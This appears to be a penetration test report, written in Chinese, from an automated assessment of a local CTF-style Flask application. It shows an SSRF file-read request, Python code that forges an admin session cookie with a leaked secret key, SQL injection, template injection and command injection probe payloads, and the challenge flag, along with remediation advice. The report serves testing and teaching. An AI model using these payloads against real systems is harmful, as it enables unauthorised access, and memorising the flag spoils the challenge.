@@ -1,0 +1,193 @@
+# Web应用渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32794/ |
+| 测试时间 | 2026-12-03 10:28 - 10:58 |
+| 任务目标 | 以admin身份登录，发现漏洞并获取flag |
+| 最终结果 | 成功获取flag，主攻击链为SSRF文件读取 |
+| Flag值 | `flag{335dd283-b8ce-4c22-b1d1-245c3f032575}` |
+
+## 2. 目标环境分析
+
+### 2.1 技术栈
+
+- 框架: Flask (Werkzeug/3.0.6)
+- 语言: Python 3.8.20
+- 渲染方式: 纯服务端Jinja2模板渲染，无前端JS框架
+- 认证机制: Flask Session Cookie (signed)
+
+### 2.2 端点清单
+
+| 路径 | 方法 | 功能 |
+|------|------|------|
+| `/` | GET | 首页，未登录重定向至/login，已登录重定向至/profile |
+| `/login` | GET, POST | 登录入口 |
+| `/register` | GET, POST | 注册入口 |
+| `/profile` | GET, POST | 个人信息页，支持文件上传和URL拉取 |
+| `/reset_password` | GET | 密码重置，声明仅localhost可访问 |
+| `/logout` | GET | 登出 |
+| `/static/style.css` | GET | 静态样式文件 |
+
+以上端点信息通过/login和/register页面HTML注释中嵌入的文档提取获得。
+
+## 3. 漏洞发现与利用
+
+### 3.1 漏洞一: SSRF -> 任意文件读取 -> 源码泄露 (Critical)
+
+| 字段 | 内容 |
+|------|------|
+| 目标URL | http://127.0.0.1:32794/profile |
+| 漏洞类型 | SSRF (Server-Side Request Forgery) |
+| 严重度 | Critical |
+| 触发参数 | profile_picture_url (POST) |
+| 根因 | 服务端使用urllib.request.urlretrieve()拉取用户提供的URL，未限制协议scheme |
+
+**攻击链复现:**
+
+步骤1 - 注册用户并登录获取session:
+```
+POST /register HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+username=testuser&password=Test1234&first_name=Test&last_name=User&email=test@example.com
+```
+
+步骤2 - 利用SSRF读取应用源码:
+```
+POST /profile HTTP/1.1
+Cookie: session=<testuser_session>
+Content-Type: multipart/form-data
+
+profile_picture_url=file:///proc/self/cwd/app.py
+```
+
+步骤3 - 访问被保存到公开目录的源码文件:
+```
+GET /static/uploads/app.py HTTP/1.1
+```
+
+**响应证据:**
+
+GET /static/uploads/app.py 返回完整Python源码，其中包含:
+- `FLAG = 'flag{335dd283-b8ce-4c22-b1d1-245c3f032575}'`
+- `app.secret_key = 'supersecretkey'`
+- admin密码明文: `adminpass`
+- 用户存储结构: Python内存字典，无SQL数据库
+
+**影响:** 攻击者可读取容器内任意文件，包括但不限于源码、环境变量(/proc/self/environ)、配置文件、系统文件。
+
+### 3.2 漏洞二: Flask SECRET_KEY硬编码导致Session伪造 (High)
+
+| 字段 | 内容 |
+|------|------|
+| 目标URL | http://127.0.0.1:32794/profile |
+| 漏洞类型 | 认证绕过 / 会话伪造 |
+| 严重度 | High |
+| 触发参数 | session (Cookie) |
+| 根因 | SECRET_KEY使用弱值"supersecretkey"，且通过漏洞一泄露 |
+
+**攻击链复现:**
+
+使用泄露的SECRET_KEY伪造admin身份session:
+```python
+from flask.sessions import SecureCookieSessionInterface
+from flask import Flask
+app = Flask(__name__)
+app.secret_key = 'supersecretkey'
+s = app.session_interface.session_serializer
+s.dumps({'username': 'admin'})
+```
+
+伪造结果:
+```
+GET /profile HTTP/1.1
+Host: 127.0.0.1:32794
+Cookie: session=eyJ1c2VybmFtZSI6ImFkbWluIn0.apTrMA.1zv9twmmLmMa9dZfMNys1DFlcCo
+```
+
+**响应证据:**
+
+HTTP/1.1 200 OK，响应体包含:
+```html
+<h3>flag{335dd283-b8ce-4c22-b1d1-245c3f032575}</h3>
+```
+
+**负向对照:** testuser session访问/profile返回200但响应体中不含flag字符串，仅含用户表单和profile picture img标签。
+
+**影响:** 即使不依赖SSRF漏洞，弱SECRET_KEY本身即可被在线爆破工具(flask-unsign)破解，实现任意用户身份伪造。
+
+### 3.3 漏洞三: /reset_password缺少认证检查 (Medium)
+
+| 字段 | 内容 |
+|------|------|
+| 目标URL | http://127.0.0.1:32794/reset_password |
+| 漏洞类型 | 访问控制缺陷 |
+| 严重度 | Medium |
+| 触发参数 | username, newpassword (GET) |
+| 根因 | 源码仅检查request.remote_addr == '127.0.0.1'，不验证认证状态或角色权限 |
+
+**分析:**
+
+源码确认逻辑:
+```python
+if request.remote_addr == '127.0.0.1':
+    users[username]['password'] = newpassword
+```
+
+本环境中因Docker端口映射（容器监听0.0.0.0:80，外部连接remote_addr为Docker bridge IP 172.17.0.1而非127.0.0.1），直接调用返回403。该部署环境意外缓解了此漏洞，但设计缺陷明确存在——任何能伪造localhost IP或从容器内部网络发起请求的攻击者可重置任意用户密码。
+
+## 4. 假设验证矩阵
+
+| 假设 | 描述 | 结论 | 证据 |
+|------|------|------|------|
+| H1 | 认证后视图存在差异，flag在admin态展示 | 部分证实 | admin态/profile含flag，testuser态不含；源码确认`flag=FLAG if username=='admin'` |
+| H2 | 注册时可通过role字段提权 | 证伪 | 注册接口无role参数；admin用户名已被占用无法重复注册 |
+| H3 | 存在隐藏端点 | 部分证实 | /profile和/reset_password未出现在爬虫结果中，通过HTML注释发现 |
+| H4 | 存在SQLi/SSTI/命令注入 | 完全证伪 | 9个payload全部返回正常行为；源码确认无SQL引擎、无render_template_string、无subprocess |
+| H5 | Session可伪造/认证可绕过 | 证实 | 使用泄露SECRET_KEY伪造admin session成功访问/profile获取flag |
+
+### 4.1 注入漏洞证伪详情 (H4)
+
+SQL注入:
+- `username=te'st` POST /register -> 302正常注册，无SQL错误
+- `username=admin'` POST /login -> 200 "Invalid username or password"，无500
+- `username=admin' OR '1'='1` POST /login -> 200 "Invalid"，未绕过认证
+- `username=admin'; WAITFOR DELAY '0:0:3'--` POST /login -> 5ms响应，无时间延迟
+
+SSTI:
+- `{{7*7}}` POST /register -> 原样存储渲染，未输出49
+- `{{7*7}}` 在/profile first_name字段 -> 原样输出
+
+命令注入:
+- `;id` POST /register -> 302正常注册，无uid=输出
+
+结构性根因: 用户存储为Python内存字典，登录逻辑为`users[username]['password'] == password`纯字符串比较；模板使用标准render_template(Jinja2 autoescape)；代码中无subprocess/os.system调用。
+
+## 5. 工具调用统计
+
+| 子任务 | 调用次数 | 成功 | 失败 |
+|--------|----------|------|------|
+| 1-1 技术指纹与页面分析 | 5 | 5 | 0 |
+| 1-2 SSRF利用与Flag获取 | 23 | 23 | 0 |
+| 1-3 认证绕过与Flag验证 | 5 | 5 | 0 |
+| 1-4 注入探测与风险落库 | 8 | 8 | 0 |
+| **合计** | **41** | **41** | **0** |
+
+## 6. 修复建议
+
+1. **SSRF**: 对profile_picture_url参数实施协议白名单(仅允许http/https)，禁止file/gopher等scheme；下载内容存储路径与Web静态目录隔离。
+2. **SECRET_KEY**: 使用密码学安全的随机值，禁止硬编码或弱口令；生产环境应通过环境变量注入。
+3. **/reset_password**: 增加认证检查(验证当前用户身份)和权限校验(仅允许admin或本人操作)；不应仅依赖IP判断。
+4. **信息泄露**: 移除HTML注释中的端点文档，生产环境禁用Werkzeug调试模式。
+
+## 7. 结论
+
+目标应用存在SSRF文件读取漏洞(Critical)，攻击者可通过该漏洞读取服务器任意文件获取完整源码，进而发现SECRET_KEY和admin密码，实现认证绕过并以admin身份访问/profile页面获取flag。Flag已通过三条独立路径验证: SSRF读取源码常量、伪造admin session、使用泄露密码直接登录admin账户。
+
+---
+
+*报告生成时间: 2026-12-03 10:58*
+*详细执行日志参见工作区目录: /home/djx/yakit-projects/aispace/3125_session_20261203_e35b3/*
